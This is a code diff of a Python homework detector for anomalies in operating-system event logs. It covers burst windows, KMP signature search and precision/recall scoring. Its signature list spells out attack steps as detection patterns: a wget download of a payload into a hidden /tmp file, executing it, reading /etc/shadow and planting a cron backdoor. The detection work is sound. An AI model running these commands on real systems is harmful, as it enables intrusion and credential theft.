@@ -1,25 +1,17 @@
-#!/usr/bin/env python3
-# -*- coding: utf-8 -*-
-"""ДЗ 3. Обнаружение аномалий в журналах событий ОС (кейс ГК «Астра») — стартовая заготовка.
-
-Заготовка — это каркас, а не решение: заполните все TODO самостоятельно
-в соответствии с КИМ-03 и правилами использования генеративного ИИ
-(docs/ai-verification.md).
-
-Журнал — CSV со строками «timestamp;process;event_type;details», где
-timestamp — время события в секундах от начала журнала (число с плавающей
-точкой), строки упорядочены по времени. Журнал и файл-ответ своего варианта:
-    python ../scripts/generate_data.py --variant N --only logs
-
-Запуск: python dz03-log-anomalies-starter.py --variant N --log <журнал.csv> --answers <ответ.csv>
+"""ДЗ 3. Обнаружение аномалий в журналах событий ОС (кейс ГК «Астра»).
+Параметры запуска и создание данных приведены в README.md.
 """
+
 from __future__ import annotations
 
 import argparse
+import json
 import random
 import statistics
 import time
 from collections import Counter
+from itertools import pairwise
+from pathlib import Path
 
 # Запись журнала: (timestamp, process, event_type, details)
 Record = tuple[float, str, str, str]
@@ -107,9 +99,9 @@ def parse_log(path: str) -> list[Record]:
             except ValueError:
                 stamp = datetime.fromisoformat(timestamp)
                 seconds = (stamp - datetime(1970, 1, 1)).total_seconds()
-            records.append(
-                (seconds, row["process"], row["event_type"], row["details"])
-            )
+            records.append((seconds, row["process"], row["event_type"], row["details"]))
+    if any(b[0] < a[0] for a, b in pairwise(records)):
+        raise ValueError("Нарушена хронология журнала")
     return records
 
 
@@ -126,8 +118,9 @@ def event_frequencies(records: list[Record]) -> HashTable:
     return frequencies
 
 
-def burst_windows(records: list[Record], event_type: str,
-                  window: float, threshold: int) -> list[tuple[float, float, int]]:
+def burst_windows(
+    records: list[Record], event_type: str, window: float, threshold: int
+) -> list[tuple[float, float, int]]:
     """Всплесковые аномалии: окна [t; t + window), где событий заданного типа
     больше threshold.
 
@@ -168,6 +161,10 @@ def find_all(text: str, pattern: str) -> list[int]:
     if not pattern or len(pattern) > len(text):
         return []
 
+    return search_kmp(text, pattern, prefix_function(pattern))
+
+
+def prefix_function(pattern: str) -> list[int]:
     pi = [0] * len(pattern)
     matched = 0
     for i in range(1, len(pattern)):
@@ -177,6 +174,11 @@ def find_all(text: str, pattern: str) -> list[int]:
             matched += 1
         pi[i] = matched
 
+    return pi
+
+
+def search_kmp(text: str, pattern: str, pi: list[int]) -> list[int]:
+    """Поиск по заранее подготовленной непустой сигнатуре."""
     matches = []
     matched = 0
     for i, char in enumerate(text):
@@ -190,17 +192,19 @@ def find_all(text: str, pattern: str) -> list[int]:
     return matches
 
 
-def find_signatures(records: list[Record],
-                    signatures: list[str]) -> list[tuple[int, str, int]]:
+def find_signatures(
+    records: list[Record], signatures: list[str]
+) -> list[tuple[int, str, int]]:
     """Сигнатурные аномалии: вхождения сигнатур в поле details.
 
     Возвращает список (номер строки журнала с нуля, сигнатура, позиция
-    вхождения в details), в порядке просмотра журнала. Использует find_all.
+    вхождения в details), в порядке просмотра журнала. Использует КМП.
     """
     matches = []
+    prepared = [(s, prefix_function(s)) for s in signatures if s]
     for i, (_, _, _, details) in enumerate(records):
-        for signature in signatures:
-            for pos in find_all(details, signature):
+        for signature, pi in prepared:
+            for pos in search_kmp(details, signature, pi):
                 matches.append((i, signature, pos))
     return matches
 
@@ -208,7 +212,6 @@ def find_signatures(records: list[Record],
 def load_answer_positions(path: str) -> set[int]:
     """Чтение файла-ответа генератора: номера строк журнала с внедрёнными
     аномалиями (для итоговой верификации детектора, не для разработки!)."""
-    import json
 
     with open(path, encoding="utf-8-sig") as stream:
         answers = json.load(stream)
@@ -220,8 +223,9 @@ def load_answer_positions(path: str) -> set[int]:
     return positions
 
 
-def detector_metrics(found_lines: set[int],
-                     answer_lines: set[int]) -> tuple[float, float]:
+def detector_metrics(
+    found_lines: set[int], answer_lines: set[int]
+) -> tuple[float, float]:
     """Точность и полнота детектора по файлу-ответу.
 
     precision = TP / (TP + FP), recall = TP / (TP + FN); при пустом
@@ -251,8 +255,9 @@ def _naive_substring_positions(text: str, pattern: str) -> list[int]:
         start = i + 1
 
 
-def _naive_burst_windows(records: list[Record], event_type: str,
-                         window: float, threshold: int) -> list[tuple[float, float, int]]:
+def _naive_burst_windows(
+    records: list[Record], event_type: str, window: float, threshold: int
+) -> list[tuple[float, float, int]]:
     """Наивный эталон окон: двойной цикл O(k²) — только для сверки на малых данных."""
     times = [t for (t, _p, e, _d) in records if e == event_type]
     result: list[tuple[float, float, int]] = []
@@ -268,19 +273,19 @@ def _naive_burst_windows(records: list[Record], event_type: str,
 # ---------------------------------------------------------------------------
 
 
-def self_check() -> None:
+def self_check(seed: int = 47) -> None:
     """Граничные и типовые случаи + сверка с эталонами из стандартной библиотеки."""
     # --- хеш-таблица: граничные случаи и сверка с dict ---
     ht = HashTable()
-    assert ht.get(("sshd", "AUTH_FAIL")) is None      # отсутствующий ключ
+    assert ht.get(("sshd", "AUTH_FAIL")) is None  # отсутствующий ключ
     ht.put(("sshd", "AUTH_FAIL"), 1)
-    ht.put(("sshd", "AUTH_FAIL"), 2)                  # обновление, а не дубль
+    ht.put(("sshd", "AUTH_FAIL"), 2)  # обновление, а не дубль
     assert ht.get(("sshd", "AUTH_FAIL")) == 2
     assert len(ht.items()) == 1
     rng = random.Random(0)
     reference: dict = {}
     ht2 = HashTable()
-    for _ in range(500):                              # сверка с эталоном dict
+    for _ in range(500):  # сверка с эталоном dict
         key = (f"proc{rng.randint(0, 9)}", f"ev{rng.randint(0, 4)}")
         value = rng.randint(0, 100)
         reference[key] = value
@@ -300,25 +305,45 @@ def self_check() -> None:
 
     # --- скользящее окно: граничные случаи и сверка с наивным эталоном ---
     assert burst_windows([], "AUTH_FAIL", WINDOW, 3) == []
-    burst = [(float(i), "sshd", "AUTH_FAIL", "x") for i in range(6)]      # всплеск
+    burst = [(float(i), "sshd", "AUTH_FAIL", "x") for i in range(6)]  # всплеск
     quiet = [(100.0 + 20.0 * i, "sshd", "AUTH_FAIL", "x") for i in range(4)]  # редкие
     events = burst + quiet
-    assert burst_windows(events, "AUTH_FAIL", WINDOW, 4) == \
-        _naive_burst_windows(events, "AUTH_FAIL", WINDOW, 4)
-    assert burst_windows(quiet, "AUTH_FAIL", WINDOW, 1) == []             # не всплеск
+    assert burst_windows(events, "AUTH_FAIL", WINDOW, 4) == _naive_burst_windows(
+        events, "AUTH_FAIL", WINDOW, 4
+    )
+    assert burst_windows(quiet, "AUTH_FAIL", WINDOW, 1) == []  # не всплеск
 
     # --- поиск сигнатур: перекрытия, отсутствие вхождений, сверка с str.find ---
     text = "abababa segfault at 0xdead segfault"
     for pattern in ("aba", "segfault", "нет такой строки", "a"):
         assert find_all(text, pattern) == _naive_substring_positions(text, pattern)
     rec: list[Record] = [(0.0, "kernel", "MSG", text)]
-    assert [(0, "segfault", 8), (0, "segfault", 27)] == find_signatures(rec, ["segfault"])
+    assert [(0, "segfault", 8), (0, "segfault", 27)] == find_signatures(
+        rec, ["segfault"]
+    )
 
     # --- метрики детектора: типовой случай и пустые множества ---
     precision, recall = detector_metrics({1, 2, 3}, {2, 3, 4})
     assert abs(precision - 2 / 3) < 1e-9 and abs(recall - 2 / 3) < 1e-9
     assert detector_metrics(set(), {1}) == (0.0, 0.0)  # детектор ничего не нашёл
-    print("self_check: OK")
+    assert sum(map(len, ht2.buckets)) == ht2.size == len(reference)
+    for slot, bucket in enumerate(ht2.buckets):
+        assert all(ht2._index(key) == slot for key, _ in bucket)
+    rng = random.Random(seed)
+    for _ in range(500):
+        times = sorted(rng.randrange(45) for _ in range(rng.randrange(60)))
+        rows = [(t, "p", rng.choice("ab"), "") for t in times]
+        assert burst_windows(rows, "a", WINDOW, 5) == _naive_burst_windows(
+            rows, "a", WINDOW, 5
+        )
+        text = "".join(rng.choices("ab", k=rng.randrange(80)))
+        pattern = "".join(rng.choices("ab", k=rng.randint(1, 8)))
+        assert find_all(text, pattern) == _naive_substring_positions(text, pattern)
+    edge = [(t, "p", "a", "") for t in (0, 0, 10)]
+    assert burst_windows(edge, "a", 10, 1) == [(0, 10, 2)] * 2
+    print(
+        "self_check: OK (500 сверок окон, 500 сверок КМП, границы и инварианты таблицы)"
+    )
 
 
 # ---------------------------------------------------------------------------
@@ -328,23 +353,23 @@ def self_check() -> None:
 REPEATS = 5
 
 
-BURST_TYPES = ('login', 'net_conn', 'exec')
+BURST_TYPES = ("login", "net_conn", "exec")
 THRESHOLD = 5
 SIGNATURES = [
-    'cmd=wget http://198.51.100.7/payload.bin -O /tmp/.cache.bin',
-    'cmd=chmod +x /tmp/.cache.bin',
-    'cmd=/tmp/.cache.bin',
-    'path=/etc/shadow',
-    'target=root method=sudo-misconfig',
-    'path=/etc/cron.d/backdoor',
+    "cmd=wget http://198.51.100.7/payload.bin -O /tmp/.cache.bin",
+    "cmd=chmod +x /tmp/.cache.bin",
+    "cmd=/tmp/.cache.bin",
+    "path=/etc/shadow",
+    "target=root method=sudo-misconfig",
+    "path=/etc/cron.d/backdoor",
 ]
 
 
 def find_all_bursts(records: list[Record]) -> dict[str, list[tuple[float, float, int]]]:
     return {
-        event: burst_windows(records, event, WINDOW, THRESHOLD)
-        for event in BURST_TYPES
+        event: burst_windows(records, event, WINDOW, THRESHOLD) for event in BURST_TYPES
     }
+
 
 def bench(fn, *args) -> float:
     """Медиана времени выполнения fn(*args) по REPEATS запускам, с прогревом."""
@@ -357,22 +382,34 @@ def bench(fn, *args) -> float:
     return statistics.median(times)
 
 
-def run_benchmarks(records: list[Record]) -> None:
+def run_benchmarks(records: list[Record], out: Path) -> None:
     """Замеры этапов детектора на префиксах журнала разного размера."""
     sizes = [n for n in (1_000, 3_000, 10_000, 30_000, 100_000) if n <= len(records)]
+    import matplotlib.pyplot as plt
+
+    results = []
     for n in sizes:
         prefix = records[:n]
-        print(f"\nn={n}:")
-        print(f"  частоты:    t={bench(event_frequencies, prefix):.6f} c")
-        window_time = bench(find_all_bursts, prefix)
-        print(f"  окно {WINDOW:.0f} c:   t={window_time:.6f} c")
-        print(f"  сигнатуры:  t={bench(find_signatures, prefix, SIGNATURES):.6f} c")
-    # График и оценка сложности приведены в report/README.md.
-
-
-# ---------------------------------------------------------------------------
-# 6. Точка входа
-# ---------------------------------------------------------------------------
+        times = (
+            bench(event_frequencies, prefix),
+            bench(find_all_bursts, prefix),
+            bench(find_signatures, prefix, SIGNATURES),
+        )
+        results.append([t * 1000 for t in times])
+    print("n   частоты, мс   окна, мс   КМП, мс")
+    for n, row in zip(sizes, results):
+        print(n, *(f"{value:.3f}" for value in row))
+    if results:
+        fig, ax = plt.subplots(figsize=(7.6, 3.8), layout="constrained")
+        for label, series, marker in zip(
+            ("Частоты", "Окна", "КМП"), zip(*results), "os^"
+        ):
+            ax.loglog(sizes, series, marker=marker, label=label)
+        ax.set(xlabel="Число записей", ylabel="Время, мс")
+        ax.legend()
+        ax.grid(True, which="both", alpha=0.22)
+        fig.savefig(out / "dz03_timings.png", dpi=210)
+        plt.close(fig)
 
 
 def main() -> None:
@@ -380,14 +417,25 @@ def main() -> None:
     ap.add_argument("--variant", type=int, required=True, help="номер варианта")
     ap.add_argument("--log", help="путь к CSV-журналу (generate_data.py --only logs)")
     ap.add_argument("--answers", help="путь к файлу-ответу с позициями аномалий")
+    ap.add_argument("--out", type=Path, default=Path(__file__).parent / "report")
     args = ap.parse_args()
+    args.out.mkdir(parents=True, exist_ok=True)
     seed = 30 + args.variant  # единый seed варианта (docs/reproducibility.md)
     random.seed(seed)
-    self_check()
+    self_check(seed)
     if args.log:
+        manifest = Path(args.log).with_name("manifest.json")
+        if manifest.is_file():
+            info = json.loads(manifest.read_text(encoding="utf-8"))
+            if (
+                info["seed"] != seed
+                or info["variant"] != args.variant
+                or "logs" not in info["sets"]
+            ):
+                ap.error("Проверьте вариант и набор logs в manifest.json")
         records = parse_log(args.log)
-        run_benchmarks(records)
-        from bisect import bisect_left
+        print(f"Вариант {args.variant}, seed={seed}, строк={len(records)}")
+        run_benchmarks(records, args.out)
 
         frequencies = event_frequencies(records)
         assert dict(frequencies.items()) == Counter((p, e) for _, p, e, _ in records)
@@ -401,13 +449,18 @@ def main() -> None:
             events = [(t, i) for i, (t, _, e, _) in enumerate(records) if e == event]
             times = [t for t, _ in events]
             print(f"Всплески {event}: {len(windows)} окон")
-            covered_until = 0
+            left = right = covered_until = 0
             for start, end, count in windows:
-                left = bisect_left(times, start)
-                right = bisect_left(times, end)
+                while left < len(times) and times[left] < start:
+                    left += 1
+                while right < len(times) and times[right] < end:
+                    right += 1
+                assert right - left == count
                 first, last = events[left][1], events[right - 1][1]
-                print(f"  строки={first}–{last}, начало={start:.3f}, "
-                      f"конец={end:.3f}, событий={count}")
+                print(
+                    f"  строки={first}–{last}, начало={start:.3f}, "
+                    f"конец={end:.3f}, событий={count}"
+                )
                 for j in range(max(left, covered_until), right):
                     found_lines.add(events[j][1])
                 covered_until = right
@@ -420,7 +473,14 @@ def main() -> None:
             fn = len(answers - found_lines)
             print(f"TP={tp}, FP={fp}, FN={fn}")
             print(f"precision={precision:.6f}, recall={recall:.6f}")
-            print(f"Ложные срабатывания (первые 20): {sorted(found_lines - answers)[:20]}")
+            for event in BURST_TYPES:
+                subset = {i for i in found_lines if records[i][2] == event}
+                print(
+                    f"{event}: TP={len(subset & answers)}, FP={len(subset - answers)}"
+                )
+            print(
+                f"Ложные срабатывания (первые 20): {sorted(found_lines - answers)[:20]}"
+            )
             print(f"Пропуски (первые 20): {sorted(answers - found_lines)[:20]}")
 
 
